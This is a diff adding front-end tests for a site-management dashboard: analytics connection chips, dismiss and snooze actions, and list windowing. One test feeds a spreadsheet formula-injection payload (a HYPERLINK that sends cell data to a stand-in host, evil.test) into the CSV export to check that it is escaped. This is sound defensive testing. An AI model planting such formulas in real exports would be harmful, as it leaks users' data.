@@ -573,6 +573,27 @@ test("Connections: every setup kind has a fix line", async () => {
   }
 });
 
+test("PR6: Connections shows the connection check's Google Analytics column, in plain words with its fix", async () => {
+  await reload();
+  const row = (site, ga4, extra = {}) => ({ site, google: "ok", bing: "ok", indexnow: "ok", wordpress: "login_ok", cf_analytics: "ok", cf_dns: "ok", ga4, detail: {}, fix: {}, ...extra });
+  S.health = { checked_at: iso(Date.now() - 3600e3), mode: "online", sources: {}, sites: [
+    row("frenchyfab.com", "ok"),
+    row("signalroom.store", "no_property", { detail: { ga4: "The engine sees no Google Analytics property for this site" },
+      fix: { ga4: "No GA4 property visible to the engine streams this site" } }),
+    row("tenderatlas.shop", "error", { detail: { ga4: "Google Analytics could not be reached" }, fix: { ga4: "Google Analytics could not be read; the next daily run tries again." } })] };
+  try {
+    await go("#/connections");
+    const card = (site) => app().querySelectorAll("article.qcard").find((a) => a.querySelector(".qcard-head").textContent.startsWith(site));
+    const chip = (site) => card(site).querySelectorAll(".chip").find((c) => c.textContent.startsWith("Google Analytics: "));
+    assert.ok(chip("frenchyfab.com"), "the column is shown");
+    assert.deepEqual([chip("frenchyfab.com").textContent, chip("frenchyfab.com").className], ["Google Analytics: ok", "chip s-ok"]);
+    assert.match(card("frenchyfab.com").textContent, /all working/);
+    assert.deepEqual([chip("signalroom.store").textContent, chip("signalroom.store").className], ["Google Analytics: none found", "chip s-warn"]);
+    assert.match(card("signalroom.store").textContent, /Google Analytics: The engine sees no Google Analytics property for this site\. Fix: No GA4 property/);
+    assert.equal(chip("tenderatlas.shop").className, "chip s-bad");
+  } finally { S.health = null; }
+});
+
 test("Pages: one site's table, with broken, conflict and owner-decision counts instead of one total", async () => {
   await reload();
   const n = NET.calls.length;
@@ -994,6 +1015,105 @@ test("dismiss and snooze go to /api/action, hide the card, and Restore brings it
   } finally { delete NET.override["POST /api/action"]; }
 });
 
+/** An engine decision about one page, as engine/actioncards.py writes it. */
+const pageDecision = (site, slug, extra = {}) => ({ id: `keywords:${site}:${slug}`, producer: "keywords", kind: "keyword", tier: 2, site,
+  url: `https://${site}/${slug}/`, title: `3 pages compete for ${slug}`, why: "Several pages answer the same search.",
+  evidence: [{ label: "Google search data", value: "3 pages", source: "gsc_search", at: iso(Date.now() - 86400e3), href: null }],
+  impact: null, revenue: null, effort_minutes: 20, risk: "low", reversible: true, execution: "manual", queue_ids: [], href: null, owner_only: false, ...extra });
+/** POST /api/action answered as functions/api/action.js does: the active rows after the write. */
+const actionServer = (body) => {
+  const until = body.action === "snooze" ? new Date(Date.now() + body.days * 86400e3).toISOString() : null;
+  const rest = (S.st.action_state || []).filter((a) => a.key !== body.key);
+  return json(200, { ok: true, action_state: body.action === "restore" ? rest : [...rest, { key: body.key, site: body.site, status: body.action === "snooze" ? "snoozed" : "dismissed", until, updated_at: new Date().toISOString() }] });
+};
+
+test("GR4: dismissing a decision about one page posts its key to /api/action and never ignores the page", async () => {
+  await reload((summary) => { summary.decisions_schema = 1; summary.decisions = [pageDecision("frenchyfab.com", "bulldog-food")]; });
+  NET.override["POST /api/action"] = actionServer;
+  try {
+    await go("#/actions?kind=keyword");
+    const key = "keywords:frenchyfab.com:bulldog-food";
+    const card = cardEl(key);
+    assert.ok(card, "the decision has its card");
+    assert.ok(!card.querySelectorAll("button").some((b) => /Ignore/.test(b.textContent)), "no page-level ignore on a decision card");
+    const urls = posts("/api/url").length, actions = posts("/api/action").length;
+    await button("Dismiss", card).click(); await settle();
+    assert.deepEqual(posts("/api/action").slice(actions).map((c) => c.body), [{ key, site: "frenchyfab.com", action: "dismiss" }]);
+    assert.equal(posts("/api/url").length, urls, "the page itself is left alone: its submissions go on");
+    assert.equal(cardEl(key), null, "gone from To decide");
+    assert.ok(!(S.st.url_state || []).some((u) => Number(u.ignored) === 1), "no page was ignored");
+  } finally { delete NET.override["POST /api/action"]; }
+});
+
+test("WD3: a page's mark changed in place moves signature() and the Actions model at once, in the same minute", async () => {
+  const site = "frenchyfab.com", url = `https://${site}/café/`, stored = new URL(url).toString();
+  await reload((summary, state) => {
+    summary.decisions_schema = 1; summary.decisions = [pageDecision(site, "thin", { url })];
+    // Requested last week: its url_state row exists, so ignoring it later does not change how many rows there are.
+    state.url_state = [{ url: stored, site, ignored: 0, requested_at: iso(Date.now() - 7 * 86400e3), note: null, updated_at: iso(Date.now() - 7 * 86400e3) }];
+  });
+  const key = `keywords:${site}:thin`;
+  const model = () => vm.runInThisContext("ActionsUI").model();
+  assert.equal(model().byKey.get(key).segment, "proposed");
+  const a = A.signature();
+  S.st.url_state[0] = { ...S.st.url_state[0], ignored: 1, updated_at: iso(Date.now()) };     // ignored in Pages, row replaced in place
+  assert.notEqual(A.signature(), a, "the signature sees the ignore");
+  assert.deepEqual([model().byKey.get(key).segment, model().byKey.get(key).hidden.via], ["closed", "url"], "no stale memo");
+  // 'Stop ignoring the page' on the card: the answer's row (the URL as the server keeps it) replaces the old one.
+  NET.override["POST /api/url"] = (body) => json(200, { ok: true, url_state: { url: new URL(body.url).toString(), site: body.site, ignored: 0, updated_at: iso(Date.now()) } });
+  try {
+    await go("#/actions?status=closed");
+    const before = posts("/api/url").length;
+    await button("Stop ignoring the page", cardEl(key)).click(); await settle();
+    assert.deepEqual(posts("/api/url").slice(before).map((c) => c.body), [{ url, site, action: "unignore" }]);
+    assert.equal(S.st.url_state.length, 1, "the row is replaced, not added twice");
+    assert.equal(model().byKey.get(key).segment, "proposed", "back in To decide at once");
+  } finally { delete NET.override["POST /api/url"]; }
+});
+
+test("WD2: a card dismissed or snoozed leaves Today, whose counts, badge and header chip agree; an urgent one stays", async () => {
+  await reload(nightData);
+  const all = G.needsYou(S.summary, S.st, null, Date.now());
+  const need = all.filter((c) => !c.optional).length;
+  const urgent = all.find((c) => c.severity === "bad" && c.key !== "site:collapse");
+  const urgentCard = AM.cardFor(AM.build(S.summary, S.st, Date.now()), urgent);
+  assert.ok(all.some((c) => c.key === "setup" && !c.optional) && urgentCard, "the night has a setup card and an urgent one");
+  const counts = () => {
+    const needs = document.getElementById("needs-h").parentNode;
+    return [needs.querySelector(".chip").textContent, document.getElementById("b-today").textContent,
+      app().querySelector(".verdict-text").textContent, document.getElementById("status-chip").textContent];
+  };
+  const rows = (status) => [{ key: "setup", site: null, status, until: status === "snoozed" ? iso(Date.now() + 3 * 86400e3) : null, updated_at: iso(Date.now()) },
+    { key: urgentCard.key, site: urgentCard.site, status: "dismissed", until: null, updated_at: iso(Date.now()) }];
+  await go("#/");
+  S.view.__today.all = true;                      // every card in the page, not only the first 5
+  await go("#/");
+  assert.ok(app().querySelector('article[data-key="setup"]'), "the setup card is on Today before it is dismissed");
+  assert.deepEqual(counts(), [String(need), String(need), `${need} things need you.`, `${need} need you`]);
+  for (const status of ["dismissed", "snoozed"]) {
+    S.st.action_state = rows(status);
+    await go("#/");
+    globalThis.renderChrome();
+    assert.equal(app().querySelector('article[data-key="setup"]'), null, `${status}: the setup card left Today`);
+    assert.ok(app().querySelector(`article[data-key="${urgent.key}"]`), `${status}: an urgent card is never hidden`);
+    assert.deepEqual(counts(), [String(need - 1), String(need - 1), `${need - 1} things need you.`, `${need - 1} need you`], status);
+  }
+  // Dismissed from Today itself: the card's Evidence sheet carries Snooze and Dismiss (by key, through /api/action).
+  S.st.action_state = [];
+  await go("#/");
+  NET.override["POST /api/action"] = actionServer;
+  try {
+    clearSheets();
+    await button("Evidence", app().querySelector('article[data-key="setup"]')).click(); await settle();
+    const before = posts("/api/action").length;
+    await button("Dismiss", lastSheet()).click(); await settle();
+    assert.deepEqual(posts("/api/action").slice(before).map((c) => c.body), [{ key: "setup", site: null, action: "dismiss" }]);
+    assert.equal(app().querySelector('article[data-key="setup"]'), null);
+    assert.deepEqual(counts(), [String(need - 1), String(need - 1), `${need - 1} things need you.`, `${need - 1} need you`]);
+    clearSheets();
+  } finally { delete NET.override["POST /api/action"]; }
+});
+
 test("signature() moves with the verification upload and with action_state", async () => {
   await reload();
   const a = A.signature();
@@ -1015,6 +1135,61 @@ test("the windowed list: a long list keeps only the cards near the screen", asyn
   assert.ok(drawn > 0 && drawn <= 20, `${drawn} drawn of 800`);
   assert.ok(Number.parseFloat(box.childNodes[2].style.height) > 100000, "the bottom spacer keeps the scroll height");
   list.detach();
+});
+
+test("WD1: when the window moves, the cards that stay are never taken out of the page, so a focused one keeps focus", async () => {
+  await reload();
+  const h_ = vm.runInThisContext("h"), UI = vm.runInThisContext("ActionsUI");
+  const frame = () => new Promise((r) => realTimeout(r, 40));
+  const box = h_("div", {});
+  let scrollY = 0, onScroll = null;
+  box.getBoundingClientRect = () => ({ top: -scrollY, height: 0 });
+  const add = globalThis.addEventListener;
+  globalThis.addEventListener = (type, fn) => { if (type === "scroll") onScroll = fn; };
+  let list;
+  try { list = UI.vlist(box, Array.from({ length: 300 }, (_, i) => i), (i) => h_("article", {}, h_("button", { type: "button" }, `card ${i}`)), { estimate: 168, overscan: 6 }); }
+  finally { globalThis.addEventListener = add; }
+  await frame();
+  const body = box.childNodes[1];
+  const before = list.range;
+  const target = body.childNodes.find((n) => n.getAttribute("data-vi") === "6");
+  // The browser blurs a focused element the moment it is taken out of the page: count every time that happens to it.
+  let parent = target.parentNode, detached = 0;
+  Object.defineProperty(target, "parentNode", { configurable: true, get: () => parent, set: (v) => { if (v === null) detached++; parent = v; } });
+  scrollY = 10 * 178;                             // ten cards down: some leave at the top, others enter at the bottom
+  onScroll(); await frame();
+  const after = list.range;
+  assert.ok(after[0] > before[0] && after[1] > before[1] && after[0] <= 6, `the window moved and still holds card 6: ${before} -> ${after}`);
+  assert.equal(detached, 0, "card 6 stayed in the page the whole time");
+  assert.deepEqual(body.childNodes.map((n) => Number(n.getAttribute("data-vi"))), Array.from({ length: after[1] - after[0] }, (_, k) => after[0] + k),
+    "every card of the window, in order, once");
+  scrollY = 0; onScroll(); await frame();          // and back up
+  assert.deepEqual(list.range, before);
+  assert.equal(detached, 0);
+  assert.deepEqual(body.childNodes.map((n) => Number(n.getAttribute("data-vi"))), Array.from({ length: before[1] }, (_, k) => k));
+  list.detach();
+});
+
+test("WD5: the prune-plan CSV turns crawled text that starts like a formula into text and quotes a bare CR", async () => {
+  const pruneCsv = vm.runInThisContext("pruneCsv");
+  const make = URL.createObjectURL;
+  let blob = null;
+  URL.createObjectURL = (b) => { blob = b; return "blob:x"; };
+  try {
+    pruneCsv("a.com", [{ decision: "noindex", url: "https://a.com/x", title: '=HYPERLINK("https://evil.test/?d="&A1,"Click")', why: "line1\rline2",
+      target: "@SUM(1+1)", bucket: "-2+3", flags: "+cmd", google_clicks_90d: 0, google_impr_90d: 12, bing_clicks: 0, bing_impr: 3, words: 450,
+      age_days: 200, inbound_links: 0 },
+    { decision: "keep", url: "https://a.com/y", title: " =1+1", why: "\tTabbed", target: null, bucket: "INDEXED", flags: "", google_clicks_90d: 9 }]);
+  } finally { URL.createObjectURL = make; }
+  const text = (await blob.text()).replace(/^﻿/, "");
+  const lines = text.split("\n");
+  assert.equal(lines.length, 3, "a CR inside a field never starts a new row");
+  assert.equal(lines[1], `noindex,https://a.com/x,"'=HYPERLINK(""https://evil.test/?d=""&A1,""Click"")","line1\rline2",'@SUM(1+1),'-2+3,'+cmd,0,12,0,3,450,200,0`);
+  assert.equal(lines[2], "keep,https://a.com/y,' =1+1,'\tTabbed,,INDEXED,,9,,,,,,");
+  for (const line of lines.slice(1)) {
+    const cells = line.match(/("([^"]|"")*"|[^,]*)(,|$)/g).map((c) => c.replace(/,$/, "").replace(/^"|"$/g, ""));
+    assert.ok(cells.every((c) => !/^\s*[=+@-]/.test(c) && !/^[\t\r]/.test(c)), line);
+  }
 });
 
 test("D4: 601 prune rows keep at most about 60 cards in the page; the bulk count still covers all 601", async () => {
